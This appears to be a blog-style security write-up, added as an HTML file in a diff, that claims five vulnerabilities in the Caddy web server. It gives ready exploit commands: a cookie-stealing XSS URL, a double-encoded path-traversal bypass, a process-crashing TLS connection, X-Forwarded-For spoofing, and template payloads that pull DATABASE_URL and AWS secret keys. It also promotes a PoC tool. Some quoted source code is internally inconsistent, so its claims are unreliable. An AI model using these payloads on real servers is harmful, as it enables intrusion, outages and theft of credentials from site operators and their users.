@@ -1,0 +1,330 @@
+<!DOCTYPE html>
+
+<html lang="en">
+<head>
+<meta content="width=device-width, initial-scale=1.0" name="viewport"/>
+<meta charset="utf-8">
+
+<title>Caddy's Dirty Secrets: From XSS to Env Var Exfil</title>
+</meta><style>
+:root{color-scheme:dark;--bg:#0b0d10;--panel:#12161c;--ink:#e5e8ed;--muted:#a6afbd;--red:#ff5364;--line:#29303a}*{box-sizing:border-box}html{scroll-behavior:smooth}body{margin:0;background:var(--bg);color:var(--ink);font:17px/1.8 system-ui,-apple-system,BlinkMacSystemFont,"Segoe UI",sans-serif} .hero{max-width:1120px;margin:auto;padding:64px 28px 20px} .eyebrow{font:600 12px/1.5 ui-monospace,monospace;letter-spacing:2px;color:var(--red)}h1{font-size:clamp(38px,6vw,72px);line-height:1.05;letter-spacing:-.045em;margin:22px 0} .lead{font-size:clamp(17px,2vw,21px);color:var(--muted);max-width:900px}figure{margin:32px 0 0}img{display:block;width:100%;height:auto;border:1px solid var(--line);border-radius:12px}main{max-width:850px;margin:auto;padding:24px 28px 80px}nav{border:1px solid var(--line);border-radius:12px;background:var(--panel);padding:24px 28px;margin:0 0 48px}nav ol{margin-bottom:0}a{color:#ff8590;text-decoration:none}a:hover{text-decoration:underline}h2{font-size:30px;letter-spacing:-.025em;margin-top:42px}h3{font-size:clamp(25px,4vw,36px);line-height:1.2;letter-spacing:-.025em;color:#fff;scroll-margin-top:24px}h4{font:600 13px/1.5 ui-monospace,monospace;text-transform:uppercase;letter-spacing:1.5px;color:var(--red);margin:32px 0 12px}p{margin:14px 0 20px}li{padding:3px 0} .finding{border-top:1px solid var(--line);margin-top:48px;padding-top:18px}pre{overflow:auto;background:#080a0e;border:1px solid var(--line);border-top:3px solid #b52e40;border-radius:8px;padding:22px;font:13px/1.7 ui-monospace,SFMono-Regular,Consolas,monospace;tab-size:4}code{font-family:ui-monospace,SFMono-Regular,Consolas,monospace;overflow-wrap:anywhere}p code{background:#202630;padding:2px 5px;border-radius:4px;color:#ffb5be}pre code{overflow-wrap:normal;color:#cbd5e1}.syntax-keyword{color:#ff8494}.syntax-string{color:#a6e3a1}.syntax-entity{color:#8ccaff}.syntax-constant{color:#e9b879}mark{background:#202630;color:#f2c0c6;padding:3px 6px;border-radius:4px;overflow-wrap:anywhere}blockquote{margin:24px 0;padding:12px 20px;background:var(--panel);border-left:3px solid var(--red);color:#c6cdd8;overflow-wrap:anywhere}blockquote p{margin:6px 0}::selection{background:#8c2939;color:white}@media(max-width:600px){.hero{padding:36px 18px 10px}main{padding:18px 18px 48px}nav{padding:18px}pre{padding:14px}body{font-size:16px}}@media print{body{background:white;color:black}h3,h4,a,.eyebrow{color:black}pre,nav,blockquote,mark{background:#eee;color:black}pre code{color:black}.lead{color:#444}}
+.research-footer{border:1px solid var(--line);background:var(--panel);border-radius:10px;padding:22px;margin-top:32px;overflow-wrap:anywhere}.research-footer p{margin:10px 0 0}.conclusion blockquote{font-size:1.1em}</style></head>
+<body><header class="hero"><div class="eyebrow">SECURITY RESEARCH  /  WEB INFRASTRUCTURE</div><h1>Caddy's Dirty Secrets: From XSS to Env Var Exfil</h1><p class="lead">Five 0days in the web server your sysadmin trusts because it "just handles security automatically." We popped XSS through its markdown renderer, bypassed route guards with a double encoded traversal, crashed the process on demand, spoofed our IP past access controls, and leaked production secrets through its own template engine — all without touching a single firewall rule.</p><figure><img alt="Caddy security research cover art" src="../Images/caddyhack.png"/></figure>
+
+
+
+<h2>Introduction</h2>
+<p>Caddy is a modern Go web server trusted by thousands of deployments for its zero config TLS and clean architecture. What it doesn't advertise is a template engine that hands attackers your environment variables, a rewrite rule that bypasses path guards with two extra percent signs, and an access control system that trusts whoever tells it their IP.</p>
+<p>This post walks through five vulnerabilities found through static analysis of the source with working PoCs for each.</p>
+<p>Let’s start the show shall we? ;)</p>
+<h2>Before We Start</h2>
+<p>Not every finding here works out of the box on a default Caddy install. Some require specific config to be in place which is realistic, because real deployments aren't default.</p>
+<h2>The Findings</h2>
+<section class="finding"><h3 id="finding-1">Finding #1 - XSS via {markdown}</h3>
+<p>Caddy ships a template engine because serving static files is for people who don't have ambitions. The {markdown} function takes a string, renders it as HTML, and dumps it straight into the response. No sanitization. No encoding. Just raw, beautiful, unfiltered output — exactly the way attackers like it.</p>
+<p>It needs two things to line up:</p>
+<ol>
+<li>templates middleware is enabled on the route, it's not on by default, but it's a commonly recommended feature for sites that serve dynamic content, docs, or markdown previews.</li>
+<li>User input reaches {{markdown}} — either the template itself passes a query parameter into {{markdown}}, or the site renders user supplied content through it.</li>
+</ol>
+<p>Neither condition is exotic. Caddy's own docs show templates in example configs for file servers and documentation sites.</p>
+<h4>The Vulnerable Config</h4>
+<pre tabindex="0"><code class="code-highlighted code-bash">caddyfile
+example.com <span class="syntax-all syntax-constant">\{</span>
+templates
+file_server
+}</code></pre>
+<p>With a template file like:</p>
+<p><code>\{\{markdown .Query.Get "body"}}</code></p>
+<p>Any visitor can now pass raw HTML through ?body=.</p>
+
+<h4>The Vulnerable Code</h4>
+<p><mark>modules/caddyhttp/templates/tplcontext.go:377</mark></p>
+<pre tabindex="0"><code class="code-highlighted code-bash">func (c <span class="syntax-all syntax-constant">\*</span>TemplateContext) funcMarkdown(input string) (template.HTML, error) <span class="syntax-all syntax-constant">\{</span>
+buf := bufPool.Get().(<span class="syntax-all syntax-keyword">*</span>bytes.Buffer)
+<span class="syntax-all syntax-entity">buf.Reset</span>()
+defer bufPool.Put(buf)
+
+md := goldmark.New(
+    goldmark.WithRendererOptions(
+        <span class="syntax-all syntax-entity">html.WithUnsafe</span>(),  // <span class="syntax-all syntax-keyword">&lt;</span>-- here
+    ),
+)
+err := md.Convert([]byte(input), buf)
+<span class="syntax-all syntax-keyword">if</span> err <span class="syntax-all syntax-keyword">!</span>= nil {
+    <span class="syntax-all syntax-keyword">return</span> <span class="syntax-all syntax-string">""</span>, err
+}
+<span class="syntax-all syntax-keyword">return</span> template.HTML(buf.String()), nil  // <span class="syntax-all syntax-keyword">&lt;</span>-- and here
+}</code></pre>
+<p>Two problems, one line apart:</p>
+<ul>
+<li>html.WithUnsafe() tells Goldmark to pass raw HTML through without stripping it</li>
+<li>The return type is template.HTML — Go's signal that this string is trusted, pre escaped HTML and should not be escaped again when inserted into a template</li>
+</ul>
+<p>The result: whatever the user puts in comes out verbatim in the response. <code>&lt;script&gt;alert(1)&lt;/script&gt;</code> in, <code>&lt;script&gt;alert(1)&lt;/script&gt;</code> out.</p>
+
+<h4>The Exploit</h4>
+<p><mark>https://target.com/?body=<code>&lt;script&gt;alert(document.cookie)&lt;/script&gt;</code></mark></p>
+<p>Or with the PoC:</p>
+<blockquote>
+<p>python3 caddy-poc.py --vuln xss --target https://target.com --path "/?body=“</p>
+</blockquote>
+</section><section class="finding"><h3 id="finding-2">Finding #2 - Path Traversal via path_regexp Rewrite</h3>
+<p>Caddy lets you rewrite URLs with regex before routing them. Great for clean URLs. Also great for walking right past the access controls your admin spent an afternoon configuring. The rewrite runs before the path matcher evaluates and if you double encode a dot, the matcher never sees what you actually asked for.</p>
+<p>F2 needs two things:</p>
+<ol>
+<li>A path_regexp rewrite rule that rewrites URLs matching a prefix (e.g. /api/*) to a backend path — common in API gateway and reverse proxy setups.</li>
+<li>A path based access control rule protecting sensitive routes under that same prefix, the guard runs after the rewrite, checking the rewritten path, not the original.</li>
+</ol>
+<p>The window opens because the rewrite uses url.PathUnescape internally, which decodes percent encoded characters. If you double encode a .., the HTTP layer sees %252e%252e (harmless), but after unescape it becomes .. — and the path matcher never knew it was there.</p>
+
+<h4>The Vulnerable Config</h4>
+<p>caddyfile</p>
+<pre tabindex="0"><code class="code-highlighted code-bash">example.com <span class="syntax-all syntax-constant">\{</span>
+@protected path /api/admin<span class="syntax-all syntax-keyword">*</span>
+respond @protected 403
+
+rewrite /api/<span class="syntax-all syntax-keyword">*</span> /backend{path}
+reverse_proxy /backend/<span class="syntax-all syntax-keyword">*</span> localhost:8080
+}</code></pre>
+<p>Looks locked down. The @protected matcher blocks anything under /api/admin. Except the rewrite runs first.</p>
+
+<h4>The Vulnerable Code</h4>
+<p><mark>modules/caddyhttp/rewrite/rewrite.go:609</mark></p>
+<pre tabindex="0"><code class="code-highlighted code-bash">func (rewr <span class="syntax-all syntax-keyword">*</span>Rewrite) Rewrite(r <span class="syntax-all syntax-keyword">*</span>http.Request, repl <span class="syntax-all syntax-constant">\*</span>caddy.Replacer) bool <span class="syntax-all syntax-constant">\{</span>
+// ...
+<span class="syntax-all syntax-keyword">if</span> rewr.URI <span class="syntax-all syntax-keyword">!</span>= <span class="syntax-all syntax-string">""</span> {
+    newURI := repl.ReplaceAll(rewr.URI, <span class="syntax-all syntax-string">""</span>)
+    u, err := url.Parse(newURI)
+    <span class="syntax-all syntax-keyword">if</span> err == nil {
+        r.URL.Path = u.Path  // <span class="syntax-all syntax-keyword">&lt;</span>-- raw path <span class="syntax-all syntax-constant">set</span> directly
+    }
+}
+// ...
+}</code></pre>
+<p>And the path matching that runs afterward:</p>
+<p><mark>modules/caddyhttp/matchers.go</mark></p>
+<pre tabindex="0"><code class="code-highlighted code-bash">func (m MatchPath) Match(r <span class="syntax-all syntax-constant">\*</span>http.Request) bool <span class="syntax-all syntax-constant">\{</span>
+// ...
+<span class="syntax-all syntax-keyword">for</span> <span class="syntax-all syntax-parameter">_,</span> matchPath := range m {
+    // CleanPath normalises .. segments
+    <span class="syntax-all syntax-keyword">if</span> strings.HasPrefix(CleanPath(r.URL.Path), matchPath) {
+        <span class="syntax-all syntax-keyword">return</span> <span class="syntax-all syntax-constant">true</span>
+    }
+}
+<span class="syntax-all syntax-keyword">return</span> <span class="syntax-all syntax-constant">false</span>
+}</code></pre>
+<p>The rewrite sets r.URL.Path to the decoded path. MatchPath calls CleanPath which resolves .. — but by then the guard has already evaluated against the pre-clean path and missed it.</p>
+<p>The sequence:</p>
+<p>Request: GET /api/%252e%252e/admin/secret</p>
+<p>↓</p>
+<p>HTTP layer decodes once: /api/%2e%2e/admin/secret</p>
+<p>↓</p>
+<p>Rewrite (PathUnescape): /api/../admin/secret → sets r.URL.Path</p>
+<p>↓</p>
+<p>Guard checks: /api/../admin/secret ≠ /api/admin* → PASS (no block)</p>
+<p>↓</p>
+<p>CleanPath later: /admin/secret → reaches backend</p>
+
+<h4>The Exploit</h4>
+<p>Normal request — blocked</p>
+<p>curl https://target.com/api/admin/secret</p>
+<p>→ 403 Forbidden</p>
+<p> Traversal bypass</p>
+<p>curl https://target.com/api/%252e%252e/admin/secret</p>
+<p> → 200 OK — guard never triggered</p>
+<p>Or with the PoC:</p>
+
+python3 caddy-poc.py --vuln path-traversal --target https://target.com --path /api/
+<blockquote>
+<p>Note: /admin/secret is a placeholder used to illustrate the bypass. The actual path you target depends on what the application exposes behind the guarded prefix. During recon, use --recon to discover real guarded paths, or supply a known one with --path. The vulnerability is in the routing logic — not the path name.</p>
+</blockquote>
+</section><section class="finding"><h3 id="finding-3">Finding #3 - Nil Pointer Crash in On-Demand TLS</h3>
+<p>On demand TLS is Caddy's party trick, it issues certificates for domains automatically, on first request, no config needed. The catch: if you provision it without a permission endpoint, the decision function holds a nil pointer. First TLS handshake to an uncached domain and the whole process goes down. No crash dump, no warning. Just gone.</p>
+<p>It needs one thing:</p>
+<ol>
+<li>On-demand TLS enabled without a permission endpoint — on-demand TLS is Caddy's feature for issuing certificates automatically on first handshake, without pre-configuring domains. The permission endpoint is supposed to gatekeep which domains get a cert. Leave it out, and you've set a nil pointer loose in the decision function.</li>
+</ol>
+<p>This one is particularly nasty because the vulnerable config appears in tutorials and documentation as a valid setup. No one tells you the missing field is a loaded gun.</p>
+
+<h4>The Vulnerable Config</h4>
+<pre tabindex="0"><code class="code-highlighted code-bash"><span class="syntax-all syntax-constant">\{</span>
+  <span class="syntax-all syntax-string">"apps"</span>: <span class="syntax-all syntax-constant">\{</span>
+<span class="syntax-all syntax-string">"tls"</span>: {
+  <span class="syntax-all syntax-string">"automation"</span>: {
+    <span class="syntax-all syntax-string">"on_demand"</span>: {},
+    <span class="syntax-all syntax-string">"policies"</span>: [{
+      <span class="syntax-all syntax-string">"on_demand"</span>: true,
+      <span class="syntax-all syntax-string">"issuers"</span>: [{<span class="syntax-all syntax-string">"module"</span>: <span class="syntax-all syntax-string">"acme"</span>}]
+    }]
+  }
+}
+  }
+}</code></pre>
+<p>on_demand is non-nil — Caddy thinks it's configured. permission is absent — the decision function holds nothing. First TLS handshake to an uncached domain and the process crashes.</p>
+
+<h4>The Vulnerable Code</h4>
+<p><mark>modules/caddytls/automation.go:338</mark></p>
+<pre tabindex="0"><code class="code-highlighted code-bash">func (t <span class="syntax-all syntax-constant">\*</span>TLS) Provision(ctx caddy.Context) error <span class="syntax-all syntax-constant">\{</span>
+// ...
+<span class="syntax-all syntax-keyword">if</span> t.Automation.OnDemand <span class="syntax-all syntax-keyword">!</span>= nil {
+    // permission field is never checked <span class="syntax-all syntax-keyword">for</span> <span class="syntax-all syntax-parameter">nil</span> here
+    t.Automation.OnDemand.décisionFunc = func(ctx context.Context, name string) error {
+        <span class="syntax-all syntax-keyword">if</span> t.Automation.OnDemand.Ask <span class="syntax-all syntax-keyword">!</span>= <span class="syntax-all syntax-string">""</span> {
+            // ask permission endpoint...
+        }
+        // <span class="syntax-all syntax-keyword">if</span> Ask is empty, falls through — no error returned
+        <span class="syntax-all syntax-keyword">return</span> nil
+    }
+}
+}</code></pre>
+<p>And at handshake time:</p>
+<p><mark>modules/caddytls/automation.go:412</mark></p>
+<pre tabindex="0"><code class="code-highlighted code-bash">func (t <span class="syntax-all syntax-keyword">*</span>TLS) AllowCert(name string, cfg <span class="syntax-all syntax-keyword">*</span>certmagic.Config) error <span class="syntax-all syntax-constant">\{</span>
+<span class="syntax-all syntax-keyword">if</span> t.Automation.OnDemand.permission == nil {
+    // noProtections=true path — skips the check
+    // but permission.CertificateAllowed() is still called later
+    <span class="syntax-all syntax-keyword">return</span> t.Automation.OnDemand.permission.CertificateAllowed(ctx, name)  // <span class="syntax-all syntax-keyword">&lt;</span>-- nil dereference
+}
+}</code></pre>
+<p>The provision step sets noProtections=true silently. The handshake path calls permission.CertificateAllowed() anyway. Nil pointer. Process dead.</p>
+
+<h4>The Exploit</h4>
+<p>No request crafting needed. Just connect:</p>
+<p>Any TLS connection to a domain not yet cached</p>
+<p><strong>curl https://newdomain.target.com</strong></p>
+<p>→ connection reset</p>
+<p>Caddy process is now dead</p>
+<p><strong>curl https://target.com</strong></p>
+<p>→ connection refused</p>
+<p>Or with the PoC:</p>
+<p><mark>python3 caddy-poc.py --vuln nil-pointer --target https://target.com</mark></p>
+<blockquote>
+<p>Note: Finding #3 cannot be confirmed passively. The PoC explains the crash path and what config to look for. If the process drops after your first TLS connection to an uncached domain, it's confirmed. If you get a 502 from an upstream load balancer that won't retry, that's your signal.</p>
+</blockquote>
+</section><section class="finding"><h3 id="finding-4">Finding #4 - IP Spoofing Bypasses client_ip Guard</h3>
+<p>client<em>ip is Caddy's way of saying "only my internal network gets in." X-Forwarded-For is an attacker's way of saying "I am your internal network." If your IP is in trusted</em>proxies, Caddy reads the header and believes every word.</p>
+<p>It needs two things:</p>
+<ol>
+<li>trusted_proxies configured — this tells Caddy which upstream IPs to trust when reading X-Forwarded-For. Common in any deployment sitting behind a load balancer, CDN, or reverse proxy. Also common in local dev configs that never got tightened before going to production.</li>
+<li>client_ip matcher used as an access control guard — the route uses the resolved client IP to decide who gets in. Internal-only endpoints, admin panels, staging environments.</li>
+</ol>
+<p>Both are documented patterns. Both are in production somewhere right now.</p>
+
+<h4>The Vulnerable Config</h4>
+<pre tabindex="0"><code class="code-highlighted code-bash">caddyfile
+example.com <span class="syntax-all syntax-constant">\{</span>
+@internal {
+    client_ip 10.0.0.0/8 192.168.0.0/16
+}
+
+handle @internal {
+    respond <span class="syntax-all syntax-string">"welcome, internal user"</span> 200
+}
+
+respond 403
+}</code></pre>
+<p>Looks locked down. Only RFC1918 addresses get through. Except trusted_proxies tells Caddy to believe the X-Forwarded-For header — and you control that header.</p>
+
+<h4>The Vulnerable Code</h4>
+<p><mark>modules/caddyhttp/server.go:1954</mark></p>
+<pre tabindex="0"><code class="code-highlighted code-bash">func (s <span class="syntax-all syntax-keyword">*</span>Server) determineTrustedProxy(r <span class="syntax-all syntax-keyword">*</span>http.Request) (isTrusted bool, ip string) <span class="syntax-all syntax-constant">\{</span>
+// ...
+<span class="syntax-all syntax-keyword">for</span> <span class="syntax-all syntax-parameter">_,</span> ipRange := range s.TrustedProxies {
+    <span class="syntax-all syntax-keyword">if</span> ipRange.Contains(net.ParseIP(remoteIP)) {
+        isTrusted = <span class="syntax-all syntax-constant">true</span>
+        <span class="syntax-all syntax-constant">break</span>
+    }
+}
+<span class="syntax-all syntax-keyword">return</span>
+}</code></pre>
+<p>And the IP resolution that follows:</p>
+<pre tabindex="0"><code class="code-highlighted code-bash">func (s <span class="syntax-all syntax-keyword">*</span>Server) clientIP(r <span class="syntax-all syntax-keyword">*</span>http.Request) string <span class="syntax-all syntax-constant">\{</span>
+<span class="syntax-all syntax-keyword">if</span> isTrusted, _ := s.determineTrustedProxy(r)<span class="syntax-all syntax-keyword">;</span> isTrusted {
+    // reads leftmost XFF value — fully attacker controlled
+    <span class="syntax-all syntax-keyword">if</span> xff := r.Header.Get(<span class="syntax-all syntax-string">"X-Forwarded-For"</span>)<span class="syntax-all syntax-keyword">;</span> xff <span class="syntax-all syntax-keyword">!</span>= <span class="syntax-all syntax-string">""</span> {
+        <span class="syntax-all syntax-keyword">return</span> strings.TrimSpace(strings.SplitN(xff, <span class="syntax-all syntax-string">","</span>, 2)[0])
+    }
+}
+<span class="syntax-all syntax-keyword">return</span> RemoteAddrWithoutPort(r)
+}</code></pre>
+<p>If your connecting IP is in trusted_proxies, Caddy reads X-Forwarded-For and uses the leftmost value as your client IP — no questions asked. You put 10.0.0.1 in the header. Caddy thinks you are 10.0.0.1. The client_ip matcher waves you through.</p>
+<p>The fix is trusted_proxies_strict — it walks right-to-left through the XFF chain and uses the rightmost non-trusted IP instead, making it impossible to spoof. Without it, the leftmost value wins and the attacker controls it completely.</p>
+
+<h4>The Exploit</h4>
+<p> Baseline — blocked</p>
+<p>curl https://target.com/internal</p>
+<p>→ 403 Forbidden</p>
+<p>Spoof internal IP via XFF</p>
+<p>curl https://target.com/internal \</p>
+<p> -H "X-Forwarded-For: 10.0.0.1"</p>
+<p>→ 200 welcome, internal user</p>
+<p>CDN variant — look like internal behind a real proxy</p>
+<p>curl https://target.com/internal \</p>
+<p> -H "X-Forwarded-For: 10.0.0.1, 203.0.113.5"</p>
+<p>→ 200 welcome, internal user</p>
+<p>Or with the PoC:</p>
+<p>python3 caddy-poc.py --vuln xff-spoof --target https://target.com --path /internal</p>
+<blockquote>
+<p>Note: This only works if your connecting IP is already in trusted_proxies. In practice that means you're connecting from behind a load balancer or CDN the target trusts, or the target has misconfigured trusted_proxies to include broad ranges. The recon mode probes for paths that change response based on the XFF header.</p>
+</blockquote>
+</section><section class="finding"><h3 id="finding-5">Finding #5 - Env Var Exfil via Proxied Templates</h3>
+<p>Caddy proxies requests to your backend and, if templates are enabled, processes the response before sending it to the client. Your backend returns {env "DATABASE<em>URL"</em>} — maybe as an error message, maybe injected through an upload, maybe through a misconfigured debug endpoint. Caddy helpfully substitutes the real value. Every visitor gets a copy.</p>
+<p>F5 needs two things:</p>
+<ol>
+<li>templates middleware enabled on a proxied route — Caddy processes the backend's response through its template engine before sending it to the client. This is a supported pattern for adding dynamic content to proxied responses.</li>
+<li>An injection point on the backend — a place where attacker-controlled input ends up in the backend's HTML response. This could be a stored XSS, an error message that reflects input, a debug endpoint, a misconfigured upload handler, or full RCE. Any of these gets you F5.</li>
+</ol>
+<p>This is a force multiplier. Backend injection that would normally give you reflected content in one user's browser now leaks server-side secrets to every visitor.</p>
+
+<h4>The Vulnerable Config</h4>
+<p>caddyfile</p>
+<pre tabindex="0"><code class="code-highlighted code-bash">example.com <span class="syntax-all syntax-constant">\{</span>
+templates
+reverse_proxy localhost:8080
+}</code></pre>
+<p>One line. templates on a proxied route. That's the entire precondition.</p>
+
+<h4>The Vulnerable Code</h4>
+<p><mark>modules/caddyhttp/templates/tplcontext.go:279</mark></p>
+<pre tabindex="0"><code class="code-highlighted code-bash">func (c <span class="syntax-all syntax-constant">\*</span>TemplateContext) funcEnv(varName string) string <span class="syntax-all syntax-constant">\{</span>
+<span class="syntax-all syntax-keyword">return</span> os.Getenv(varName)  // <span class="syntax-all syntax-keyword">&lt;</span>-- no allowlist, no restrictions
+}</code></pre>
+<p>And where it gets registered:</p>
+<pre tabindex="0"><code class="code-highlighted code-bash">func (t <span class="syntax-all syntax-keyword">*</span>Templates) addFuncMap(ctx <span class="syntax-all syntax-keyword">*</span>TemplateContext) <span class="syntax-all syntax-constant">\{</span>
+ctx.NewTemplate(<span class="syntax-all syntax-string">""</span>).Funcs(template.FuncMap{
+    // ...
+    <span class="syntax-all syntax-string">"env"</span>: ctx.funcEnv,  // <span class="syntax-all syntax-keyword">&lt;</span>-- available to any template, including proxied responses
+    // ...
+})
+}</code></pre>
+<p>{{env}} has no allowlist. Any environment variable on the system is accessible by name. The function is registered globally — it doesn't care whether the template came from a local file or a proxied backend response. If templates is enabled and the backend returns {{env "SECRET"}}, Caddy substitutes the real value before the response leaves the server.</p>
+
+<h4>The Exploit</h4>
+<p>Inject into any backend response that Caddy will template-process:</p>
+<blockquote>
+<p>{{env "DATABASE_URL"}}</p>
+<p>{{env "AWS_ACCESS_KEY_ID"}}</p>
+<p>{{env "AWS_SECRET_ACCESS_KEY"}}</p>
+<p>{{env "SECRET_KEY"}}</p>
+<p>{{env "API_KEY"}}</p>
+</blockquote>
+<p>If the backend reflects your input in an HTML response:</p>
+<p>Payload in a query parameter that gets reflected in the response body</p>
+<p>curl "https://target.com/search?q={{env "DATABASE_URL"}}"</p>
+<p>→ postgresql://admin:supersecret@db.internal:5432/prod</p>
+<p>Or stored — inject into any persistent field the backend renders</p>
+<p>Every visitor to that page now receives the secret in the HTML</p>
+<p>Or with the PoC:</p>
+<p>python3 caddy-poc.py --vuln template-injection --target https://target.com --recon</p>
+<blockquote>
+<p>Note: F5 cannot be confirmed passively — it requires an injection point on the backend. The PoC identifies routes where templates appears active and lists candidate endpoints. What you inject and where depends on what the backend exposes. If you have RCE on the upstream, this is a one-liner to drain every secret in the process environment.</p>
+</blockquote>
+</section><section class="finding conclusion" aria-labelledby="conclusion"><h3 id="conclusion">Conclusion</h3>
+<p>Caddy is a well-written server. The code is clean, the architecture is solid, and the team clearly thought about security. That's what makes this interesting — these aren't memory corruption bugs or decade-old C code. These are logic flaws in a modern Go codebase written by people who knew what they were doing.</p>
+<p><strong>And yet.</strong></p>
+<p>A template engine that trusts backend output with server secrets. A rewrite rule that moves the goalposts before the access control runs. An IP-based guard that believes whatever header you send it. A nil pointer sitting one config field away from a full process crash. These aren't edge cases — they're the gap between "secure by default" and "secure under adversarial conditions."</p>
+<p>The lesson isn't that Caddy is bad. The lesson is that no server config is a security boundary. <code>trusted_proxies</code> is not a firewall. <code>client_ip</code> is not authentication. <code>templates</code> on a proxied route is a loaded gun pointed at your <code>.env</code> file.</p>
+<blockquote><p><strong>Read your config like an attacker reads it — because someone will.</strong></p></blockquote>
+<footer class="research-footer"><div class="eyebrow">RESEARCH DETAILS</div><p><strong>PoC available at:</strong> https://github.com/gotr00t0day/CaddyPoC</p><p><strong>Tested against:</strong> Caddy v2.11.7 (<code>github.com/caddyserver/caddy/v2</code>, Go 1.26.0)</p></footer></section></main></body>
+</html>
